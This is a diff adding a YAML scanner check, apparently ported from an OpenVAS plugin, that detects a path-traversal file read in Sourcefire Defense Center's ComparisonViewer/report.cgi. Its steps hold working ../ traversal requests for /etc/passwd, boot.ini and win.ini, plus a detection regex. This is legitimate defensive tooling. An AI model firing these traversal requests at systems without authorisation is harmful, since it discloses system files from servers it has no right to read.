@@ -1,0 +1,136 @@
+# Sourcefire Defense Center — local file read in ComparisonViewer/report.cgi (file parameter)
+#
+# ComparisonViewer/report.cgi of Sourcefire Defense Center before 4.10.2.3 opens the file named by its file
+# parameter without restricting the path, so ../ sequences read any file the web server can open.
+#
+# Detection (QoD 75, read-only): under the web root and /cgi-bin, login.cgi must answer 200 with a
+# "Sourcefire Inc" page; then GET <dir>/ComparisonViewer/report.cgi?file=../../../../../etc/passwd must return
+# a passwd line (root:...:0:0), or the same request for boot.ini / windows/win.ini must return its content,
+# while the request for a random non-existent file returns none of them.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_sourcefire_defense_center_52887.nasl (GPL-2.0-only).
+# Improvement over the NASL: a control request for a random missing file filters out servers that return the
+# same text for any request.
+#
+# Requests go through tcp_connect so the ../ sequences reach the server byte for byte.
+uid: 408aa267-82b6-4a33-9173-4db894646e17
+name: "Sourcefire Defense Center ComparisonViewer report.cgi local file read"
+description: |
+  The ComparisonViewer/report.cgi script of Sourcefire Defense Center before 4.10.2.3 reads the file named by
+  its file parameter without restricting the path, so a request made of ../ sequences returns arbitrary local
+  files.
+
+  This check looks for the Defense Center login page (HTTP 200 and a Sourcefire Inc page) under the web root
+  and /cgi-bin, then requests report.cgi with a traversal to /etc/passwd, and to boot.ini and
+  windows/win.ini. The issue is reported when the reply holds a passwd line or the content of one of the
+  Windows files while a request for a random non-existent file holds none of them. Nothing is written to the
+  target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [sourcefire, defense-center, lfi, path-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2012/gb_sourcefire_defense_center_52887.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/52887"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/cgi-bin"]
+
+  - id: init-passwd
+    action: set_var
+    var_name: passwd
+    var_value: {connected: false, banner: ""}
+
+  - id: init-boot
+    action: set_var
+    var_name: boot
+    var_value: {connected: false, banner: ""}
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: gate
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/login.cgi HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: page
+
+  - id: read-passwd
+    action: tcp_connect
+    condition: "page.connected && type_of(page.banner) == \"string\" && stridx(page.banner, \"Sourcefire Inc\") >= 0 && ereg(\"^HTTP/1\\\\.[01] 200\", page.banner)"
+    port: "{{port}}"
+    send: "GET {{dir}}/ComparisonViewer/report.cgi?file=../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: passwd
+
+  - id: read-boot
+    action: tcp_connect
+    condition: "page.connected && type_of(page.banner) == \"string\" && stridx(page.banner, \"Sourcefire Inc\") >= 0 && ereg(\"^HTTP/1\\\\.[01] 200\", page.banner)"
+    port: "{{port}}"
+    send: "GET {{dir}}/ComparisonViewer/report.cgi?file=../../../../../boot.ini HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: boot
+
+  - id: read-win
+    action: tcp_connect
+    condition: "page.connected && type_of(page.banner) == \"string\" && stridx(page.banner, \"Sourcefire Inc\") >= 0 && ereg(\"^HTTP/1\\\\.[01] 200\", page.banner)"
+    port: "{{port}}"
+    send: "GET {{dir}}/ComparisonViewer/report.cgi?file=../../../../../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: win
+
+  - id: control
+    action: tcp_connect
+    condition: "page.connected && type_of(page.banner) == \"string\" && stridx(page.banner, \"Sourcefire Inc\") >= 0 && ereg(\"^HTTP/1\\\\.[01] 200\", page.banner)"
+    port: "{{port}}"
+    send: "GET {{dir}}/ComparisonViewer/report.cgi?file=../../../../../etc/{{sc.ctl}} HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b) || ereg("\\[boot loader\\]", b) || ereg("for 16-bit app support", b);
+      let any = hit.call(txt.call(passwd)) || hit.call(txt.call(boot)) || hit.call(txt.call(win));
+      #{ ok: page.connected && type_of(page.banner) == "string" && stridx(page.banner, "Sourcefire Inc") >= 0 && ctl.connected && any && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Sourcefire Defense Center report.cgi local file read"
+        description: "A request to ComparisonViewer/report.cgi with ../ sequences in the file parameter returned the content of a system file, while a request for a random non-existent file returned nothing of the kind: any file readable by the web server can be disclosed."
+        remediation: "Upgrade Sourcefire Defense Center to 4.10.2.3 or later and do not expose the web interface to untrusted users."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/ComparisonViewer/report.cgi?file=../../../../../etc/passwd returned system file content; a random non-existent file did not"
+      stop: true
